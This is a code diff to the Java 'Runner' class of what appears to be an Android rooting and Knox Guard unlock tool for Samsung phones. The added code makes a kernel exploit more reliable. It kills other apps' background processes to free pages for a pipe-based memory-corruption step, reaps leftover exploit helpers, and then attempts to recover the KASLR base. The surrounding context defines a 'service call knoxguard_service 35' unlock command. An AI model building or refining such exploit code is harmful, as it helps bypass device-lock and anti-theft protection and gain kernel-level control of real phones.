@@ -1,7 +1,9 @@
 package df.root;
 
+import android.app.ActivityManager;
 import android.content.Context;
 import android.content.pm.ApplicationInfo;
+import android.content.pm.PackageManager;
 import android.os.SystemClock;
 
 import java.io.BufferedReader;
@@ -16,6 +18,7 @@ import java.nio.charset.StandardCharsets;
 import java.nio.file.Files;
 import java.nio.file.Path;
 import java.nio.file.Paths;
+import java.util.List;
 import java.util.Map;
 import java.util.concurrent.TimeUnit;
 import java.util.concurrent.atomic.AtomicBoolean;
@@ -32,6 +35,7 @@ import java.util.regex.Pattern;
 final class Runner {
 
     private static final String TAG = "dfroot";
+    private static final String KG_PACKAGE = "com.samsung.android.kgclient";
     private static final String KG_SERVICE = "knoxguard_service";
     private static final String KG_UNLOCK = "service call " + KG_SERVICE + " 35";
     private static final String KGTA_ASSET = "kgta_helper";
@@ -226,6 +230,13 @@ final class Runner {
         File log = new File(files, "exploit.log");
         reporter.report("\n=== exploit ===\n");
 
+        // The p0 pipe oracle only reclaims the corrupted page when the page
+        // allocator has room to recycle it; under a booting device's memory
+        // pressure every attempt missed (gate hits=0). Drop cached background
+        // processes and wait for free pages before the first attempt.
+        relieveMemory(ctx, reporter);
+        reportStrays(reapStrays(), reporter);
+
         String virtualBase = null;
         long p0Deadline = SystemClock.elapsedRealtime() + P0_BUDGET_MS;
         for (int attempt = 1; attempt <= P0_MAX_ATTEMPTS; attempt++) {
@@ -236,6 +247,7 @@ final class Runner {
             }
             //noinspection ResultOfMethodCallIgnored
             log.delete();
+            reportStrays(reapStrays(), reporter);
             reporter.report("[exploit] p0 virtual-base attempt " + attempt + "/"
                     + P0_MAX_ATTEMPTS + "\n");
             int rc = runPayload(helper, payload, log, reporter,
@@ -254,6 +266,7 @@ final class Runner {
             }
         }
         if (virtualBase == null) {
+            reportStrays(reapStrays(), reporter);
             reporter.report("[exploit] could not recover the virtual KASLR base\n");
             return -1;
         }
@@ -367,6 +380,117 @@ final class Runner {
             found = matcher.group(1);
         }
         return found;
+    }
+
+    private static final long RELIEF_FREE_TARGET_KB = 512L * 1024L;
+    private static final long RELIEF_WAIT_MS = 20000L;
+
+    /** Drops background processes of other apps and waits for free pages. */
+    private static void relieveMemory(Context ctx, IReporter reporter) {
+        int killed = 0;
+        try {
+            ActivityManager am = (ActivityManager) ctx.getSystemService(
+                    Context.ACTIVITY_SERVICE);
+            PackageManager pm = ctx.getPackageManager();
+            if (am != null && pm != null) {
+                String self = ctx.getPackageName();
+                List<ApplicationInfo> apps = pm.getInstalledApplications(0);
+                for (ApplicationInfo app : apps) {
+                    if (app == null || self.equals(app.packageName)) {
+                        continue;
+                    }
+                    if ((app.flags & ApplicationInfo.FLAG_SYSTEM) != 0) {
+                        continue;
+                    }
+                    if (KG_PACKAGE.equals(app.packageName)) {
+                        continue;
+                    }
+                    try {
+                        am.killBackgroundProcesses(app.packageName);
+                        killed++;
+                    } catch (Throwable ignored) {
+                    }
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        long start = SystemClock.elapsedRealtime();
+        long free = memFreeKb();
+        reporter.report("[exploit] memory relief killed=" + killed
+                + " free=" + (free / 1024L) + "MB\n");
+        if (free <= 0L) {
+            return;
+        }
+        while (free < RELIEF_FREE_TARGET_KB
+                && SystemClock.elapsedRealtime() - start < RELIEF_WAIT_MS) {
+            sleepQuiet(1000L);
+            free = memFreeKb();
+        }
+        reporter.report("[exploit] memory ready free=" + (free / 1024L)
+                + "MB waited=" + (SystemClock.elapsedRealtime() - start) + "ms\n");
+    }
+
+    private static long memFreeKb() {
+        try (BufferedReader reader = new BufferedReader(new InputStreamReader(
+                new FileInputStream("/proc/meminfo"), StandardCharsets.UTF_8))) {
+            String line;
+            while ((line = reader.readLine()) != null) {
+                if (line.startsWith("MemFree:")) {
+                    String[] parts = line.trim().split("\\s+");
+                    if (parts.length >= 2) {
+                        return Long.parseLong(parts[1]);
+                    }
+                    return 0L;
+                }
+            }
+        } catch (Throwable ignored) {
+        }
+        return 0L;
+    }
+
+    /**
+     * Kills exploit helpers left behind by an earlier pass or app generation.
+     * They run as our uid and keep the pipe pages they prepared, so a failed
+     * pass would otherwise shrink the page pool for the next one.
+     */
+    private static int reapStrays() {
+        int killed = 0;
+        String[] names = new File("/proc").list();
+        if (names == null) {
+            return 0;
+        }
+        int self = android.os.Process.myPid();
+        for (String name : names) {
+            if (name.isEmpty() || !Character.isDigit(name.charAt(0))) {
+                continue;
+            }
+            int pid;
+            try {
+                pid = Integer.parseInt(name);
+            } catch (Throwable t) {
+                continue;
+            }
+            if (pid == self) {
+                continue;
+            }
+            try {
+                byte[] raw = Files.readAllBytes(Paths.get("/proc", name, "cmdline"));
+                String cmd = new String(raw, StandardCharsets.UTF_8);
+                if (!cmd.contains(CVE_HELPER_LIB)) {
+                    continue;
+                }
+                android.os.Process.killProcess(pid);
+                killed++;
+            } catch (Throwable ignored) {
+            }
+        }
+        return killed;
+    }
+
+    private static void reportStrays(int strays, IReporter reporter) {
+        if (strays > 0) {
+            reporter.report("[exploit] reaped " + strays + " stray exploit process(es)\n");
+        }
     }
 
     private static String readText(File file, int maxBytes) {
